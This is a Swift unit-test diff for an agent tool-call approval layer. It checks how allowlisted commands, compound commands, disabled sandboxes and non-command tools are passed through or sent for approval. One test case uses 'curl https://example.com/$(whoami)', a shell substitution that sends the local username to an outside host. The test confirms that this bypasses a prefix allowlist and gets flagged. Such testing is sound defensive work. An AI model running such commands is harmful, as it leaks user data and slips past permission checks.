@@ -738,4 +738,261 @@ final class AgyHookTranslatorTests: XCTestCase {
         )
         XCTAssertNil(AgyHookTranslator.makeCompletionNotice(from: errorInput, isSubagent: true, now: fixedDate))
     }
+
+    func testEvaluatePreToolUseAndConfirmationAllowlistEndToEnd() {
+        let allModes: [ApprovalManagementMode] = [.notifyOnly, .smartManaged, .strict]
+
+        // 1. Whitelisted BypassSandbox command is silent across all modes.
+        let whitelistedBypass = AgyHookInput(
+            conversationId: "c-allow-bypass",
+            workspacePaths: ["/repo"],
+            cwd: "/repo",
+            toolCall: AgyToolCall(
+                id: "t-ab",
+                name: "run_command",
+                args: ["CommandLine": .string("swift test --filter Core"), "BypassSandbox": .bool(true)]
+            )
+        )
+        let allowSwiftTest = AgyPermissionSettings(allow: ["command(swift test)"])
+        for mode in allModes {
+            XCTAssertEqual(
+                AgyHookTranslator.evaluatePreToolUse(input: whitelistedBypass, mode: mode, nativeSettings: allowSwiftTest),
+                .passThrough,
+                "mode=\(mode)"
+            )
+            XCTAssertFalse(
+                AgyHookTranslator.mayRequireTerminalConfirmation(
+                    input: whitelistedBypass,
+                    mode: mode,
+                    nativeSettings: allowSwiftTest
+                ),
+                "mode=\(mode)"
+            )
+        }
+
+        // 2. Compound command: fully whitelisted -> silent; partially whitelisted -> alerts.
+        let compoundCommand = AgyHookInput(
+            conversationId: "c-compound",
+            workspacePaths: ["/repo"],
+            cwd: "/repo",
+            toolCall: AgyToolCall(
+                id: "t-cmp",
+                name: "run_command",
+                args: ["CommandLine": .string("git status && git push origin feat"), "BypassSandbox": .bool(true)]
+            )
+        )
+        let allowBoth = AgyPermissionSettings(allow: ["command(git status)", "command(git push)"])
+        let allowStatusOnly = AgyPermissionSettings(allow: ["command(git status)"])
+        for mode in allModes {
+            XCTAssertEqual(
+                AgyHookTranslator.evaluatePreToolUse(input: compoundCommand, mode: mode, nativeSettings: allowBoth),
+                .passThrough,
+                "mode=\(mode)"
+            )
+            XCTAssertFalse(
+                AgyHookTranslator.mayRequireTerminalConfirmation(
+                    input: compoundCommand,
+                    mode: mode,
+                    nativeSettings: allowBoth
+                ),
+                "mode=\(mode)"
+            )
+
+            XCTAssertTrue(
+                AgyHookTranslator.mayRequireTerminalConfirmation(
+                    input: compoundCommand,
+                    mode: mode,
+                    nativeSettings: allowStatusOnly
+                ),
+                "mode=\(mode)"
+            )
+            if mode == .notifyOnly {
+                XCTAssertEqual(
+                    AgyHookTranslator.evaluatePreToolUse(
+                        input: compoundCommand,
+                        mode: mode,
+                        nativeSettings: allowStatusOnly
+                    ),
+                    .passThrough
+                )
+            } else if case .requireApproval(let risk, _) = AgyHookTranslator.evaluatePreToolUse(
+                input: compoundCommand,
+                mode: mode,
+                nativeSettings: allowStatusOnly
+            ) {
+                XCTAssertEqual(risk, .externalPush)
+            } else {
+                XCTFail("Expected partially whitelisted compound command to require approval in mode=\(mode)")
+            }
+        }
+
+        // 3. Sandbox disabled: non-whitelisted command alerts; whitelisted command is silent.
+        let normalCmd = AgyHookInput(
+            conversationId: "c-sbx-off",
+            workspacePaths: ["/repo"],
+            cwd: "/repo",
+            toolCall: AgyToolCall(
+                id: "t-sbx",
+                name: "run_command",
+                args: ["CommandLine": .string("swift test"), "BypassSandbox": .bool(false)]
+            )
+        )
+        let sandboxDisabled = AgyPermissionSettings(terminalSandboxEnabled: false)
+        let sandboxDisabledWithAllow = AgyPermissionSettings(
+            allow: ["command(swift test)"],
+            terminalSandboxEnabled: false
+        )
+        for mode in allModes {
+            XCTAssertTrue(
+                AgyHookTranslator.mayRequireTerminalConfirmation(
+                    input: normalCmd,
+                    mode: mode,
+                    nativeSettings: sandboxDisabled
+                ),
+                "mode=\(mode)"
+            )
+            if mode == .notifyOnly {
+                XCTAssertEqual(
+                    AgyHookTranslator.evaluatePreToolUse(input: normalCmd, mode: mode, nativeSettings: sandboxDisabled),
+                    .passThrough
+                )
+            } else if case .requireApproval(let risk, _) = AgyHookTranslator.evaluatePreToolUse(
+                input: normalCmd,
+                mode: mode,
+                nativeSettings: sandboxDisabled
+            ) {
+                XCTAssertEqual(risk, .shellCommand)
+            } else {
+                XCTFail("Expected sandbox-disabled command to require approval in mode=\(mode)")
+            }
+
+            XCTAssertEqual(
+                AgyHookTranslator.evaluatePreToolUse(
+                    input: normalCmd,
+                    mode: mode,
+                    nativeSettings: sandboxDisabledWithAllow
+                ),
+                .passThrough,
+                "mode=\(mode)"
+            )
+            XCTAssertFalse(
+                AgyHookTranslator.mayRequireTerminalConfirmation(
+                    input: normalCmd,
+                    mode: mode,
+                    nativeSettings: sandboxDisabledWithAllow
+                ),
+                "mode=\(mode)"
+            )
+        }
+
+        // 4. Dynamic shell construct disables prefix allow.
+        let dynamicCurl = AgyHookInput(
+            conversationId: "c-dyn",
+            workspacePaths: ["/repo"],
+            cwd: "/repo",
+            toolCall: AgyToolCall(
+                id: "t-dyn",
+                name: "run_command",
+                args: ["CommandLine": .string("curl https://example.com/$(whoami)")]
+            )
+        )
+        let allowCurl = AgyPermissionSettings(allow: ["command(curl)"])
+        XCTAssertTrue(
+            AgyHookTranslator.mayRequireTerminalConfirmation(
+                input: dynamicCurl,
+                mode: .smartManaged,
+                nativeSettings: allowCurl
+            )
+        )
+        if case .requireApproval(let risk, _) = AgyHookTranslator.evaluatePreToolUse(
+            input: dynamicCurl,
+            mode: .smartManaged,
+            nativeSettings: allowCurl
+        ) {
+            XCTAssertEqual(risk, .externalPush)
+        } else {
+            XCTFail("Expected dynamic shell construct curl to require approval")
+        }
+
+        // 5. Whitelisted non-command tools are silent across all modes.
+        let nonCommandCases: [(AgyHookInput, [String])] = [
+            (
+                AgyHookInput(
+                    conversationId: "c-edit-allow",
+                    workspacePaths: ["/repo"],
+                    cwd: "/repo",
+                    toolCall: AgyToolCall(id: "t-e", name: "edit_file", args: ["Path": .string("/outside/file.swift")])
+                ),
+                ["write_file(/outside/*)"]
+            ),
+            (
+                AgyHookInput(
+                    conversationId: "c-read-allow",
+                    workspacePaths: ["/repo"],
+                    cwd: "/repo",
+                    toolCall: AgyToolCall(id: "t-r", name: "read_file", args: ["Path": .string("/outside/notes.md")])
+                ),
+                ["read_file(/outside/*)"]
+            ),
+            (
+                AgyHookInput(
+                    conversationId: "c-del-allow",
+                    workspacePaths: ["/repo"],
+                    cwd: "/repo",
+                    toolCall: AgyToolCall(id: "t-d", name: "delete_file", args: ["Path": .string("/repo/tmp/cache.txt")])
+                ),
+                ["write_file(/repo/tmp/*)"]
+            ),
+            (
+                AgyHookInput(
+                    conversationId: "c-mcp-allow",
+                    workspacePaths: ["/repo"],
+                    cwd: "/repo",
+                    toolCall: AgyToolCall(
+                        id: "t-m",
+                        name: "call_mcp_tool",
+                        args: ["ServerName": .string("google-drive"), "ToolName": .string("search")]
+                    )
+                ),
+                ["mcp(google-drive/*)"]
+            ),
+            (
+                AgyHookInput(
+                    conversationId: "c-url-allow",
+                    workspacePaths: ["/repo"],
+                    cwd: "/repo",
+                    toolCall: AgyToolCall(
+                        id: "t-u",
+                        name: "read_url",
+                        args: ["Url": .string("https://docs.antigravity.google/hooks")]
+                    )
+                ),
+                ["read_url(antigravity.google)"]
+            ),
+            (
+                AgyHookInput(
+                    conversationId: "c-unk-allow",
+                    workspacePaths: ["/repo"],
+                    cwd: "/repo",
+                    toolCall: AgyToolCall(id: "t-k", name: "custom_tool", args: ["foo": .string("bar")])
+                ),
+                ["tool(custom_tool)"]
+            )
+        ]
+
+        for (input, rules) in nonCommandCases {
+            let settings = AgyPermissionSettings(allow: rules)
+            for mode in allModes {
+                XCTAssertEqual(
+                    AgyHookTranslator.evaluatePreToolUse(input: input, mode: mode, nativeSettings: settings),
+                    .passThrough,
+                    "tool=\(input.toolCall?.name ?? "") mode=\(mode)"
+                )
+                XCTAssertFalse(
+                    AgyHookTranslator.mayRequireTerminalConfirmation(input: input, mode: mode, nativeSettings: settings),
+                    "tool=\(input.toolCall?.name ?? "") mode=\(mode)"
+                )
+            }
+        }
+    }
 }
